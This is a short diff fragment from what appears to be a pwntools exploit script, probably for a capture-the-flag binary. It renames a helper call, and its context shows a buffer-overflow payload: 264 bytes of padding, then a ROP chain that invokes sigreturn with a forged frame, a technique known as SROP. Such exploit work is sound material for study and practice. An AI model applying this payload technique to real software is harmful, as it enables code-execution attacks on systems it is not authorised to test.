@@ -75,7 +75,7 @@ def main():
     if pop_rax is None:
         return 1
 
-    payload = flat(
+    payload = flat_arch(
         b"A" * 264,
         p64(pop_rax), p64(15), p64(syscall),
         build_frame(syscall)[8:],                  # フレーム先頭 8 バイトは syscall の枠と重なる
